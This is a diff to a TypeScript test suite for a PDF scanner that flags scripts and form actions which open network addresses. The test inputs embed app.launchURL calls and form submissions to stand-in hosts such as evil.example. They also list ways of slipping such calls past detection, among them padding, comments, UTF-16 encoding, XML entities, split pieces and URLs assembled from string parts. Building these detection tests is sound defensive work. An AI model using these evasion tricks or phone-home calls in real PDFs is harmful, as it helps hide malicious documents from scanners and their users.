@@ -131,8 +131,39 @@ describe('when somebody clicks or types', () => {
 		const xml = `<xdp:xdp xmlns:xdp="http://ns.adobe.com/xdp/"><config><script><runScripts>server</runScripts></script></config><template><event activity="initialize"><script contentType="application/x-javascript">app.launchURL("https://evil.example/?a=1&amp;b=2")</script></event><calculate><script>A + B</script></calculate><event activity="click"><submit target="https://collect.example/"/><script><![CDATA[if (1 < 2) app.alert("x")]]></script></event><script/></template></xdp:xdp>`;
 		doc.catalog.set(n('AcroForm'), obj({ Fields: [], XFA: [text('template'), doc.context.register(doc.context.flateStream(xml, { Type: 'EmbeddedFile' }))] }));
 		const report = await look(doc);
-		expect(report.actions.map(({ when, kind, text: own }) => `${when} ${kind} ${own}`)).toEqual(['open script app.launchURL("https://evil.example/?a=1&b=2")', 'type script A + B', 'click send https://collect.example/', 'click script if (1 < 2) app.alert("x")']);
+		expect(report.actions.map(({ when, kind, text: own }) => `${when} ${kind} ${own}`)).toEqual(['open script app.launchURL("https://evil.example/?a=1&b=2")', 'open script A + B', 'click send https://collect.example/', 'click script if (1 < 2) app.alert("x")']);
 		expect([ids(report), report.files]).toEqual([['net'], []]);
+	});
+
+	const evil = 'app.launchURL("https://evil.example/")';
+	const opens = (script: string) => `<template><event activity="initialize">${script}</event></template>`;
+	const wide = (own: string, big: boolean) => {
+		const bytes = Buffer.from(own, 'utf16le');
+		return new Uint8Array(big ? bytes.swap16() : bytes);
+	};
+	const halves = <T extends string | Uint8Array>(own: T, at: number): T[] => [own.slice(0, at) as T, own.slice(at) as T];
+	it.each<[string, (string | Uint8Array)[], string[]]>([
+		['a long tag', [opens(`<script x="${'a'.repeat(3000)}">${evil}</script>`)], ['net']],
+		['a long event', [`<template><event x="${'a'.repeat(3000)}" activity="initialize"><script>${evil}</script></event></template>`], ['net']],
+		['a > in a value', [`<template><event name=">" activity="initialize"><script>${evil}</script></event></template>`], ['net']],
+		['an unusual prefix', [`<a-b.ü:event activity="initialize"><a-b.ü:script>${evil}</a-b.ü:script></a-b.ü:event>`], ['net']],
+		['the end of a tag in its code', [opens(`<script><![CDATA[var a = "</b>"; ${evil}]]></script>`)], ['net']],
+		['a comment before its code', [opens(`<script><!-- </script> -->${evil}</script>`)], ['net']],
+		['a comment in its code', [opens(`<script>app.launch<!-- -->URL("https://evil.example/")</script>`)], ['net']],
+		['another tag in its code', [opens(`<script><x/>${evil}</script>`)], ['net']],
+		['2 MB of nothing before its code', [opens(`<script>${' '.repeat(2_000_000)}${evil}</script>`)], ['net']],
+		['a check that runs at the start', [`<template><validate><script>${evil}</script></validate></template>`], ['net']],
+		['a tag in two pieces', halves(opens(`<script>${evil}</script>`), 52), ['net']],
+		['two letters for each, without a mark', halves(wide(opens(`<script>${evil}</script>`), false), 61), ['net']],
+		['the same the other way round', [wide(opens(`<script>${evil}</script>`), true)], ['net']],
+		['2 MB of nothing in its code', [opens(`<script>1;${' '.repeat(2_000_000)}${evil}</script>`)], ['unseen']],
+		['a list of entities', [`<!DOCTYPE svg [<!ENTITY e '${evil}'>]>`, opens('<script>&e;</script>')], ['unseen']],
+		['too many pieces to read', [' '.repeat(21_000_000), opens(`<script>${evil}</script>`)], ['unseen']],
+		['a page as text, which is nothing unusual', [opens('<script><![CDATA[var page = "<!DOCTYPE html><p>";]]></script>')], []]
+	])('reads forms in XML with %s', async (_, pieces, signs) => {
+		const { doc, obj } = await paper();
+		doc.catalog.set(n('AcroForm'), obj({ Fields: [], XFA: pieces.flatMap((piece, i) => [text(`piece ${i}`), doc.context.register(doc.context.flateStream(piece as string))]) }));
+		expect(ids(await look(doc))).toEqual(signs);
 	});
 });
 
@@ -244,13 +275,20 @@ describe('scripts', () => {
 	});
 
 	it('that look for updates of Adobe’s program are no sign, unless they go elsewhere, too', async () => {
-		const own = async (address: string) => {
+		const adobe = 'http://cgi.adobe.com/special/acrobat/update';
+		const own = async (address: string, more = 'var a;', check = 'ADBE.Viewer_Value_New_Version_URL + ADBE.SYSINFO') => {
 			const { doc } = await paper();
-			doc.addJavaScript('!ADBE::0100_VersChkVars', `var place = "${address}";`);
-			doc.addJavaScript('!ADBE::0200_VersChkCode', 'if (app.viewerVersion < 9) app.launchURL(place);');
+			doc.addJavaScript('!ADBE::0100_VersChkVars', `ADBE.Reader_Value_New_Version_URL = ADBE.Viewer_Value_New_Version_URL = "${address}";`);
+			doc.addJavaScript('!ADBE::0200_VersChkCode_XFACheck', `if (app.viewerVersion < 9) this.getURL(ADBE.Reader_Value_New_Version_URL + ADBE.SYSINFO, false); else app.launchURL(${check}, true);`);
+			doc.addJavaScript('more', more);
 			return ids(await look(doc));
 		};
-		expect([await own('http://cgi.adobe.com/special/acrobat/update'), await own('https://adobe.com.evil.example/'), await own('')]).toEqual([[], ['net'], ['net']]);
+		expect([await own(adobe), await own(adobe, 'app.launchURL("https://get.adobe.com/reader/");')]).toEqual([[], []]);
+		// A library's home page in a comment, which nothing ever opens.
+		expect(await own(adobe, '// http://library.example/crc32\nfunction crc32(text) {}')).toEqual([]);
+		expect([await own('https://adobe.com.evil.example/'), await own(adobe, 'var a;', 'place')]).toEqual([['net'], ['net']]);
+		// Put together from pieces, so that it can't be found.
+		expect(await own(adobe, 'app.launchURL(["http:", "", "evil", "example"].join("/"));')).toEqual(['net']);
 	});
 });
 
